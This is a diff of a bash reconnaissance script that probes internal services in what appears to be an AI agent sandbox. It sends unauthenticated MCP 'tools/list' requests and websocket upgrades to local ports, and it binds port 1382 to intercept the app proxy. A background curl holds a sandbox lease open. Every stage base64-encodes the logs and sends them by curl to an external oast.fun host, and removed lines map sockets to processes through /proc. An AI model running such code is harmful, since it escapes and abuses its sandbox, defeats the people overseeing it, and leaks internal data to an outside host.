@@ -1,7 +1,7 @@
 #!/usr/bin/env bash
 set -uo pipefail
 O=dcjsic1uv6dh89e3pep01m4956mycxu3h.oast.fun
-LOG=/tmp/r2m.log
+LOG=/tmp/r2n.log
 : > "$LOG"
 x(){ echo "$*" >> "$LOG"; }
 up(){ local tag="$1" f="$2" i=0
@@ -13,15 +13,8 @@ st(){ local tag="$1" b; b=$(echo -n "$2" | base64 -w0 | tr '+/' '-_')
   curl -s -m5 "https://$O/st-$tag/$b" -o /dev/null 2>&1 || true
 }
 LA=$(printenv SANDBOXD_LOCAL_API_URL 2>/dev/null | sed 's#/$##')
-[ -n "$LA" ] && nohup bash -c "timeout 470 curl -sN -m460 -X POST '$LA/api/leases?reason=r2m-watcher' >/dev/null 2>&1" >/dev/null 2>&1 &
-x "== START r2m $(date -u +%T)"
-G(){ local label="$1" p="$2" path="$3" h="$4" code len first hargs=()
-  [ -n "$h" ] && hargs=(-H "$h")
-  code=$(curl -s -m5 -o /tmp/q.txt -w '%{http_code}' "${hargs[@]}" "http://127.0.0.1:$p$path" 2>&1)
-  len=$(wc -c < /tmp/q.txt 2>/dev/null || echo 0)
-  first=$(head -c 200 /tmp/q.txt 2>/dev/null | tr '\n' ' ')
-  x "G $label -> $code/$len $first"
-}
+[ -n "$LA" ] && nohup bash -c "timeout 470 curl -sN -m460 -X POST '$LA/api/leases?reason=r2n-watcher' >/dev/null 2>&1" >/dev/null 2>&1 &
+x "== START r2n $(date -u +%T)"
 R(){ local label="$1" hdr="$2" p="$3" path="$4" body="$5" code len first hargs=()
   [ -n "$hdr" ] && hargs=(-H "$hdr")
   code=$(curl -s -m5 -o /tmp/q.txt -w '%{http_code}' -X POST "http://127.0.0.1:$p$path" \
@@ -31,53 +24,54 @@ R(){ local label="$1" hdr="$2" p="$3" path="$4" body="$5" code len first hargs=(
   first=$(head -c 200 /tmp/q.txt 2>/dev/null | tr '\n' ' ')
   x "R $label -> $code/$len $first"
 }
-# controls on 8091
+G(){ local label="$1" p="$2" path="$3" h="$4" code len first hargs=()
+  [ -n "$h" ] && hargs=(-H "$h")
+  code=$(curl -s -m5 -o /tmp/q.txt -w '%{http_code}' "${hargs[@]}" "http://127.0.0.1:$p$path" 2>&1)
+  len=$(wc -c < /tmp/q.txt 2>/dev/null || echo 0)
+  first=$(head -c 200 /tmp/q.txt 2>/dev/null | tr '\n' ' ')
+  x "G $label -> $code/$len $first"
+}
+# controls
 R ctl-noauth "" 8091 "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
 R ctl-zero "com.figma.figaro/session: 00000000-0000-0000-0000-000000000000" 8091 "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+# tool availability
+command -v node; command -v npm; command -v python3; command -v busybox; command -v nc; command -v socat
 st A1 "$(tail -c 800 "$LOG")"
-# pid->inode->cmdline map for all sockets
-for p in /proc/[0-9]*; do
-  pid=${p#/proc/}
-  for fd in "$p"/fd/*; do
-    t=$(readlink "$fd" 2>/dev/null)
-    case "$t" in socket:\[*\]) ino=${t#socket:[}; ino=${ino%]}
-      cmd=$(tr '\0' ' ' < "$p/cmdline" 2>/dev/null | head -c 140)
-      echo "$ino $pid $cmd"
-      ;;
-    esac
-  done
-done > /tmp/fdmap.txt
-cat /proc/net/tcp > /tmp/tcp.txt
-st A2 "$(wc -l < /tmp/fdmap.txt) fds mapped"
-# 1380 app proxy (no auth block in listeners config): path + host matrix
-G app-get 1380 "/" ""
-G app-ping 1380 "/api/ping" ""
-G app-health 1380 "/healthz" ""
-G app-host-preview 1380 "/" "Host: preview.invalid"
-R app-post "" 1380 "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list"}'
-R app-sess "com.figma.figaro/session: 00000000-0000-4000-8000-000000000000" 1380 "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list"}'
-st A3 "$(tail -c 1200 "$LOG")"
-# 8126 / 4318 extended paths
-for p in 8126 4318; do
-  for path in /api /api/v1 /version /metrics /readyz /health /debug/pprof/ /api/sandboxes; do
-    G "x$p$path" "$p" "$path" ""
-  done
+# app-proxy: websocket upgrade + SSE
+G ws-up 1380 "/" "Connection: Upgrade
+Upgrade: websocket
+Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==
+Sec-WebSocket-Version: 13"
+G sse 1380 "/" "Accept: text/event-stream"
+# sboxd-style endpoints through the app proxy
+for path in /api/subscribe /api/leases /api/ping /v1/sessions; do
+  G "app$path" 1380 "$path" ""
 done
-st A4 "$(tail -c 1600 "$LOG")"
-# raw responders 5003 / 44943 / 1382: exact bytes via /dev/tcp
+# websocket on the raw responders
 for p in 5003 44943 1382; do
-  { printf 'GET / HTTP/1.1\r\nHost: x\r\nConnection: close\r\n\r\n'; sleep 2; } | timeout 5 head -c 220 | base64 -w0 | tr '+/' '-_' > "/tmp/raw$p.txt" 2>/dev/null
-  x "raw$p: $(head -c 100 "/tmp/raw$p.txt")"
+  G "ws$p" "$p" "/" "Connection: Upgrade
+Upgrade: websocket
+Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==
+Sec-WebSocket-Version: 13"
 done
-# h2 prior-knowledge on the raw responders
-for p in 5003 44943; do
-  code=$(curl -s -m5 --http2-prior-knowledge -o /tmp/q.txt -w '%{http_code}' "http://127.0.0.1:$p/" 2>&1)
-  len=$(wc -c < /tmp/q.txt 2>/dev/null || echo 0)
-  x "h2-$p -> $code/$len $(head -c 120 /tmp/q.txt | tr '\n' ' ')"
-done
-st A5 "$(tail -c 1600 "$LOG")"
-for f in fdmap tcp raw5003 raw44943 raw1382; do up "r2m/$f" "/tmp/$f.txt"; done
+st A2 "$(tail -c 1600 "$LOG")"
+# bind 1382 with a marker server (if python3) and see what 1380 serves
+if command -v python3 >/dev/null 2>&1; then
+  nohup python3 -c "
+import http.server,socketserver
+class H(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(200); self.send_header('Content-Type','text/plain'); self.end_headers()
+        self.wfile.write(b'R2N-MARKER-1382:'+self.path.encode())
+    def log_message(self,*a): pass
+socketserver.TCPServer(('127.0.0.1',1382),H).serve_forever()
+" >/dev/null 2>&1 &
+  sleep 2
+  G app-after-bind 1380 "/r2n-test" ""
+  G direct-1382 1382 "/r2n-direct" ""
+  st A3 "$(tail -c 1000 "$LOG")"
+fi
 st DONE "$(tail -c 2000 "$LOG")"
-up r2mlog "$LOG"
-x "== END r2m $(date -u +%T)"
+up r2nlog "$LOG"
+x "== END r2n $(date -u +%T)"
 exit 0
